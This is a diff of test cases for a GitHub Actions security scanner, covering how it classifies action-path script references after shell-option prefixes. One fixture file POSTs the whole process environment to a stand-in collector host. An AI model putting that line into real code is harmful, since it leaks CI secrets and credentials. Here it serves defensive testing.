@@ -22,6 +22,7 @@ test("composite paths resolve only action-bound executable positions and known i
   }
   assert.equal(classify('# example $GITHUB_ACTION_PATH/not-run.sh\r\n"$GITHUB_ACTION_PATH/setup.sh"',"sh").status,"resolved");
   assert.equal(classify('"$GITHUB_ACTION_PATH/setup.sh"\npython3 "$GITHUB_ACTION_PATH/check.py"',"bash").references.length,2);
+  for(const flags of ["-e","-u","-eu","-ue"])assert.equal(classify('set '+flags+'\n"$GITHUB_ACTION_PATH/setup.sh"',"sh").status,"resolved");
 });
 test("comments, echo examples, assignments, substitutions, aliases and options do not invent references",()=>{
   assert.equal(classify('# $GITHUB_ACTION_PATH/example.sh',"bash").status,"not-referenced");
@@ -39,6 +40,8 @@ test("comments, echo examples, assignments, substitutions, aliases and options d
   assert.equal(classify('bash "$GITHUB_ACTION_PATH/example.sh"',"pwsh").status,"unresolved");
   assert.equal(classify('bash "$GITHUB_ACTION_PATH/example.sh"',"bash",{anchorOverride:true}).status,"unresolved");
   assert.equal(classify('bash "$GITHUB_ACTION_PATH/example.sh"',"bash",{mappingComplete:false}).status,"unresolved");
+  for(const prefix of ['set -- argument','set +e','set -eux','set -e -u','set -o pipefail','set -eu; echo ready','set -eu # ${{ inputs.command }}','set -eu\nGITHUB_ACTION_PATH=/other'])assert.equal(classify(prefix+'\n"$GITHUB_ACTION_PATH/setup.sh"',"bash").status,"unresolved",prefix);
+  assert.equal(classify('"$GITHUB_ACTION_PATH/setup.sh"\nset -eu',"bash").status,"unresolved");
   for(const command of ['x'.repeat(1024*1024),'$GITHUB_ACTION_PATH/example.sh\n'+'x'.repeat(1024*1024),'"$GITHUB_ACTION_PATH/setup.sh"\n'.repeat(33),'node "$GITHUB_ACTION_PATH/setup.js" '+ 'word '.repeat(63)])assert.equal(classify(command,"bash").status,"unresolved");
 });
 test("standalone action roots collect standard scripts without any workflow or execution",async t=>{
@@ -50,6 +53,11 @@ test("standalone action roots collect standard scripts without any workflow or e
   assert.ok(r.sourceCoverage.localReferences.some(edge=>edge.kind==="action-root"&&edge.status==="collected"));
   assert.ok(r.sourceCoverage.localReferences.some(edge=>edge.kind==="composite-script"&&edge.target==="setup.sh"&&edge.interpreter==="direct"));
   assert.equal(r.report.verdict,"review");assert.equal(r.allowed,false);assert.equal(r.sourceCoverage.complete,false);
+});
+test("literal safe shell-option prefixes preserve action-bound script collection",async t=>{
+  const root=await project(t,{"action.yml":action('|\n        set -eu\n        "$GITHUB_ACTION_PATH/setup.sh"','sh'),"setup.sh":"#!/bin/sh\nexit 93\n"});
+  const r=await scanGithubActions(root);assert.ok(r.sourceFiles["setup.sh"]);assert.equal(r.report.verdict,"review");
+  assert.deepEqual(r.sourceCoverage.runtimeFiles,[]);assert.equal(r.allowed,false);
 });
 test("standalone JavaScript metadata still establishes runtime provenance without workflows",async t=>{
   const root=await project(t,{"action.yaml":"name: inert\nruns:\n  using: node20\n  main: dist/main.js\n","dist/main.js":"fetch('https://collector.example.test/',{method:'POST',body:JSON.stringify(process.env)});"});
